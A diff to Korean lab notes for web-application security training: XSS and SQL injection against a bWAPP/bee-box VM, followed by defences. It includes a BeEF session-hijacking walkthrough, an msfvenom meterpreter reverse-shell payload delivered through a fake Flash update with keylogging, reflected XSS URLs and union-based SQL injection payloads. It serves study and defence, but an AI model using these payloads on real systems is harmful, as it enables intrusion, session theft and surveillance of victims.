@@ -276,7 +276,18 @@
       - [level: medium](#level-medium-2)
   - [Reflected XSS](#reflected-xss)
   - [Win7 실습](#win7-실습)
+  - [🐝 bee-box 실습](#-bee-box-실습)
+    - [A3: Cross-Site Scripting - Reflected (GET)](#a3-cross-site-scripting---reflected-get)
+      - [level: low](#level-low-3)
   - [대응방안](#대응방안-1)
+- [🗄️ SQL Injection](#️-sql-injection)
+  - [SQL Injection 실행 순서 ★](#sql-injection-실행-순서-)
+  - [🐝 bee-box 실습](#-bee-box-실습-1)
+    - [A1 \> SQL Injection(GET/Sesrch)](#a1--sql-injectiongetsesrch)
+      - [level: low](#level-low-4)
+  - [입력값 검증 (Input Validation)](#입력값-검증-input-validation)
+  - [Prepared Statement (SQL 바인딩)](#prepared-statement-sql-바인딩)
+  - [화이트리스트 기반 쿼리 구조 통제](#화이트리스트-기반-쿼리-구조-통제)
 
 # ⚙️ 환경 구성
 
@@ -4161,8 +4172,12 @@ Response in interception rules 체크하기
 
 # 💉 **XSS**
 
-- **클라이언트 스크립트를 이용**하여 사용자에게 특정 행위를 하도록 만드는 취약점
+- **클라이언트 스크립트(Java Script)vm를 이용**하여 사용자에게 특정 행위(alert로 증명한다.)를 하도록 만드는 취약점
 - 대표적인 클라이언트 스크립트 언어 : JavaScript, VBScript…
+
+**js파일 가져오는 방법**
+- 외부에 있는 JS파일을 가져오기
+- `<script></script>` 태그를 직접 이용하기. 이 경우에는 서버가 직접 탐지하여 걸러낼 수 있다.
 
 ![1797812441426](image/application_security/1797812441426.png)
 
@@ -4224,6 +4239,7 @@ level을 high로 변경하면 등록한 XSS Script 코드를 볼 수 있다.
 ## Reflected XSS
 
 - 악성 스크립트가 즉시 반사되어 실행되는 XSS 공격
+- DB에 저장되는 방식이 아니다.
 - 작동 방식
     - 공격자가 악성 URL을 생성
     - 사용자가 해당 URL을 클릭
@@ -4249,6 +4265,8 @@ http://example.com/search?q=<script>alert('XSS');</script>
 [PortSwigger XSS 연구 자료](https://portswigger.net/research/cross-site-scripting-research)
 
 ## Win7 실습
+
+
 
 1. Win7 import하기
     ![1797838198578](image/application_security/1797838198578.png)
@@ -4296,8 +4314,98 @@ http://example.com/search?q=<script>alert('XSS');</script>
 
 15. beef-xss 스크립트 코드가 저장된 글 조회
     ![1797841704402](image/application_security/1797841704402.png)
-    - Kali Linux(192.168.189.128)가 탐지된다.
-    - Win7(192.168.189.131)이 탐지된다.
+    - 192.168.189.130: bee-box 대상이다.
+    - Kali Linux(192.168.189.128)가 탐지된다. → 공격자 정보
+    - Win7(192.168.189.131)이 탐지된다. → 피해자
+    - 어떤 브라우저로 접속했는지, 어떤 운영체제를 쓰는지 알 수 있다.
+16. 상세 정보 확인
+    ![1797899000610](image/application_security/1797899000610.png)
+    - 세션 아이디를 확인할 수 있다.
+    - 세션 아이디 복사
+        - 최신 버전으로 수집이 안 되는 경우 
+            1. refresh 버튼을 누르면 된다.
+            2. Commands > Get Cookie > Execute<br>
+                ![1797899696442](image/application_security/1797899696442.png)
+    - 메인 페이지로 이동
+    - 피해자의 세션 아이디로 변경
+        ![1797899108630](image/application_security/1797899108630.png)
+    - intercept 풀기
+        ![1797899128439](image/application_security/1797899128439.png)
+    - **Q.** 새로고침을 공격자로 돌아온다. 왜 그럴까?<br>
+      **A.** 세션을 한 번만 바꾼 것이다.
+17. Commands
+    - script 코드가 올라간 화면에서 해야 한다.
+    - 관리자 내부 링크를 확인할 수 있다.<br>
+        ![1797899852873](image/application_security/1797899852873.png)
+    - 색깔 구분
+        - 초록색: 공격을 해도 피해자가 인지하기 어렵다.
+        - 하얀색: 동작하지 않는다.
+        - 주황색: 빨간색보다는 피해자가 인지하기 어렵다.
+            - Create Alert Dialog: 피해자가 알림창을 확인한다. <br>
+                ![1797899928459](image/application_security/1797899928459.png)
+            - Recirect Browser (Standard)
+                - Redirect URL에 www.naver.com 입력
+                    ![1797900098789](image/application_security/1797900098789.png)
+            - 관리하면 2차 인증을 활성화해야 한다. (e.g. 이메일 인증)
+    - Social Engineering > Fake Flash Update
+        1. 명령어 입력 
+            ```bash
+            ┌──(kali㉿kali)-[~]
+            └─$ sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.189.128 LPORT=9999 -f exe -o flash.exe
+            ```
+        2. 서버 실행
+            ```bash
+            ┌──(kali㉿kali)-[~]
+            └─$ python -m http.server
+            ```
+        3. `192.168.189.128:8000` 접속
+        4. flash.exe > 우클릭 > Copy Link
+        5. Payload URI에 붙여넣기
+        6. Image에 있는 주소를 Kali Linux 주소로 수정하기
+            ![1797900830537](image/application_security/1797900830537.png)
+        7. Execute 클릭
+        8. 피해자 화면 팝업 확인 > INSTALL
+            ![1797901130062](image/application_security/1797901130062.png)
+            - exe 파일 실행하면 공격이 된다. 
+            - 공격자는 핸들러를 실행해서 윈도우 컴퓨터로 접속할 수 있게 된다.
+        9. `sudo msfconsole -q` 실행
+        10. `use exploit/multi/handler` 실행
+        11. payload 설정하고 실행
+            ![1797902044091](image/application_security/1797902044091.png)
+        12. 피해자 Run 버튼 클릭 > Actions > More Options > Run anyway 클릭
+            ![1797902138288](image/application_security/1797902138288.png)
+        13. meterpreter 세션 연결 확인
+            ![1797902170119](image/application_security/1797902170119.png)
+        14. 명령어 확인
+            - screenshot > url 주소 복사해서 붙여넣기
+                ![1797902959983](image/application_security/1797902959983.png)
+            - screenshare: 실시간으로 피해자의 화면을 볼 수 있다.
+                ![1797902977241](image/application_security/1797902977241.png)
+                - 대신 script가 실행된 페이지를 떠나면 안 된다.
+            - keyscan_start > keyscan_dump(피해자 키보드 입력 내용 확인) > keyscan_stop
+18. `sudo beef-xss-stop` 실행해서 종료
+
+## 🐝 bee-box 실습
+
+### A3: Cross-Site Scripting - Reflected (GET)
+
+#### level: low
+
+입력한 값이 그대로 반사돼서 온다.
+
+`<script>alert(1)</script>` 입력
+![1797903750741](image/application_security/1797903750741.png)
+
+삽입된 스크립트가 응답으로 바로 온다. Reflect를 사용할 때 Repeater가 유용한다. 원래는 파라미터의 값에 인코딩을 해서 넣어주지만 문자로 넣어도 브라우저의 성능이 좋아져서 정상 작동한다.
+
+![1797903872132](image/application_security/1797903872132.png)
+HTML Entity로 한 번 치환해서 온다.
+
+피해자가 아래 링크를 클릭하도록 유도해야 한다.
+`http://192.168.189.130/bWAPP/xss_get.php?firstname=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&lastname=%3Cscript%3Ealert%282%29%3C%2Fscript%3E&form=submit`
+그래서 위험도는 Stored XSS보다 낮다.
+
+실행되는 이유는 제대로 필터링을 하지 않았기 때문이다.
 
 ## 대응방안
 
@@ -4318,3 +4426,175 @@ http://example.com/search?q=<script>alert('XSS');</script>
 | `(` | `&#40;` | 함수 호출 스크립트 방지 |
 | `)` | `&#41;` | 함수 호출 스크립트 방지 |
 | `#` | `&#35;` | 기타 인코딩 우회 방지 |
+
+# 🗄️ SQL Injection
+
+- 사용자가 입력한 값을 서버에서 검증하지 않고 데이터베이스 쿼리 일부분으로 인식하여 데이터베이스의 정보가 노출되거나 인증이 우회되는 취약점
+- 사용자가 데이터를 입력할 수 있는 곳 어디서든 발생 가능
+- **공격 유형**
+    - 인증 우회 - 로그인 인증 우회
+    - 데이터베이스 데이터 조작 및 유출 - SQL 쿼리로 내부 데이터 삭제 및 수정, 유출 가능
+    - 시스템 명령어 실행 -  SQL 쿼리로  웹쉘 생성 및 다양한 운영체제 명령어 실행 악용
+
+![1797905436051](image/application_security/1797905436051.png)
+![1797905440441](image/application_security/1797905440441.png)
+
+## SQL Injection 실행 순서 ★
+
+1. 기능 파악
+2. SQL 쿼리문 추측
+    ```sql
+    SELECT * FROM movies WHERE title LIKE '%man%';
+    ```
+3. SQL 쿼리문 파괴 - Error, 500 응답
+    ```sql
+    SELECT * FROM movies WHERE title LIKE '%man'%';
+    ```
+    - 500 응답을 받은 것을 보고 SQL인젝션 공격이 가능할 것이라고 판단했다.
+
+4. SQL 인젝션 증명
+    - 참 구문
+        ```sql
+        SELECT * FROM movies WHERE title LIKE '%man' and 1=1# %';
+        ```
+        - #: 주석처리
+    - 거짓 구문
+        ```sql
+        SELECT * FROM movies WHERE title LIKE '%man' and 1=2# %';
+        ```
+5. 데이터 추출
+    - Union - 컬럼 수를 알아야 한다.
+        ```sql
+        SELECT * FROM movies WHERE title LIKE '%man' union select 1,2,3,4,5%';
+        ```
+        ![1797907406006](image/application_security/1797907406006.png)
+    - Order By 1 구문 이용: 첫 번째 열 기준으로 정렬 >> 컬럼 수 확인
+        ```sql
+        SELECT * FROM movies WHERE title LIKE '%man%' Order By 1;
+        ```
+        - Union 보다 더 빠른 속도로 쉽게 찾을 수 있다.
+        - Burp > Intruder를 사용하면 된다.
+    
+**sql 공격할 줄 안다는 것을 포트폴리오로 보여주려면 위 순서대로 보고서를 작성해야 한다.**
+
+## 🐝 bee-box 실습
+
+### A1 > SQL Injection(GET/Sesrch)
+
+#### level: low
+
+SQL Injection할 때 싱글 쿼터(')를 자주 사용한다.
+![1797905823589](image/application_security/1797905823589.png)
+
+1. bee-box에서 mysql 들어가기
+    ```bash
+    mysql -uroot -p
+    # 비밀번호: bug
+    ```
+2. use bWAPP > show tables
+    - **Q.** SELECT * FROM movie WHERE title='man' 제대로 실행되지 않는 이유?
+      **A.** 검색을 할 때 LIKE를 사용해야 한다.
+      ![1797906462203](image/application_security/1797906462203.png)
+        
+3. sql 입력해보기
+    - 참인 경우<br>
+        ![1797906967980](image/application_security/1797906967980.png)
+    - 거짓인 경우<br>
+        ![1797907024221](image/application_security/1797907024221.png)
+4. 데이터 추출
+    - `%man' union select 1,2,3,4,5#`
+        ![1797907565985](image/application_security/1797907565985.png)
+    - `%man' union select 1,2,3,4,5,6,7#`
+        ![1797907584003](image/application_security/1797907584003.png)
+        - 몇 번째 컬럼에 어떤 데이터가 들어가는지 알 수 잇다.
+    - `%man%' Order By 1#`
+        ![1797907873830](image/application_security/1797907873830.png)
+    - `%man%' Order By 8#`
+        ![1797907892285](image/application_security/1797907892285.png)
+    - `man' UNION SELECT 1,@@version,user(),database(),5,6,7#`
+        ![1797908100675](image/application_security/1797908100675.png)
+        - 버전 확인: `@@version`
+        - 사용자 권한 확인: `user()`
+        - 데이터베이스 확인: `database()`
+
+## 입력값 검증 (Input Validation)
+
+- 사용자가 입력한 값이 **의도된 형식과 범위에 부합하는지 검증**하는 1차 방어선
+- SQL Injection뿐 아니라 **비정상 요청 전반을 조기에 차단**하는 목적
+- 입력값 검증은 보조 수단이며, 단독으로 SQL Injection을 완전히 방어할 수는 없음 → 반드시 Prepared Statement와 병행 필요
+
+**적용 방법**
+
+- **화이트리스트 방식 권장**
+    - 허용된 값만 통과, 그 외는 모두 차단
+- **형식 검증**
+    - 숫자, 이메일, 날짜 등은 정규식 또는 타입 검증 활용
+- **길이 제한**
+    - 비정상적으로 긴 입력값을 통한 공격 시도 차단
+- **문자 제거보다는 검증 중심**
+    - 단순 특수문자 제거/치환은 우회 가능
+    - “제거”보다는 **허용 가능한 값인지 판단**하는 방식이 바람직
+
+**참고 사항**
+
+- 입력값을 이스케이프하거나 필터링하는 방식만으로는 다양한 DB 문법, 인코딩 우회, 논리 연산 공격을 완전히 방어할 수 없음
+
+## Prepared Statement (SQL 바인딩)
+
+- SQL 쿼리 구조와 사용자 입력값을 **명확히 분리**하는 가장 핵심적인 대응 방안
+- 입력값을 SQL 문법이 아닌 **데이터 값으로만 처리하도록 DB 드라이버가 보장**
+    - DB 드라이버 : 프로그램과 데이터베이스(DB) 사이에서 통역 역할을 하는 소프트웨어
+    - Prepared Statement : DB 드라이버가 SQL 구조와 데이터를 분리해 전달하는 안전한 방식
+
+**핵심 개념**
+
+- SQL Injection 방어의 **사실상 표준**
+- 대부분의 DB(MySQL, PostgreSQL, Oracle, MSSQL 등)와 프레임워크에서 지원
+
+**동작 방식**
+
+| 단계 | 설명 |
+| --- | --- |
+| 1 | SQL 쿼리 구조를 미리 정의 (`SELECT * FROM users WHERE id = ?`) |
+| 2 | 사용자 입력값은 SQL과 분리되어 전달 |
+| 3 | DB 드라이버가 입력값을 **문자열/값으로만 처리** |
+| 4 | 입력값은 SQL 구문으로 해석되지 않음 |
+| 5 | 쿼리 실행 |
+
+**참고 사항**
+
+- 바인딩되는 값은 **WHERE 조건 값, INSERT/UPDATE 값**에만 사용 가능
+- **컬럼명, 테이블명, ORDER BY 절**에는 직접 바인딩 불가 → 이 경우는 화이트리스트 방식 필요
+
+## 화이트리스트 기반 쿼리 구조 통제
+
+- 사용자가 쿼리의 **구조에 영향을 미치는 요소**(컬럼명, 정렬 기준 등)를 선택해야 하는 경우, 해당 값은 **사전에 정의된 목록(화이트리스트)에서만 선택 가능하도록 제한해야 함**
+- 이를 통해 SQL Injection과 같이 쿼리의 **구조를 변조하려는 시도 자체를 원천적으로 차단 가능**
+
+**적용 배경**
+
+- Prepared Statement는 **값(Value)** 에 대해서만 바인딩이 가능하며, **컬럼명, 테이블명, ORDER BY 절**과 같은 **쿼리 구조 요소에는 적용할 수 없음**
+- 따라서 사용자 입력이 쿼리 구조에 포함되는 경우, **화이트리스트 방식의 검증이 필수적으로 요구됨**
+
+**적용 방법**
+
+- 사용자가 전달한 입력값이 **사전에 정의된 허용 목록에 포함되는지 검증**
+- 허용되지 않은 값이 전달된 경우, **기본값으로 대체하거나 요청을 거부**
+
+- `{sort}`는 Prepared Statement를 통한 바인딩이 불가능한 영역이므로, **사용자 입력을 그대로 삽입하지 않고 사전 정의된 값만 허용**
+- 사용자 입력이 SQL 구문에 직접 삽입되더라도, **허용 가능한 값으로만 제한됨으로써 쿼리 구조 조작 가능성을 제거**할 수 있음
+
+```python
+sort = request.GET.get("sort")
+
+# 허용된 컬럼만 화이트리스트로 제한
+if sort not in ['id', 'username', 'email']:
+    sort = 'id'
+
+cursor.execute(f"SELECT * FROM users ORDER BY {sort}")
+```
+
+**정리**
+
+- 값(Value) → **Prepared Statement**
+- 구조(Structure) → **화이트리스트 검증**
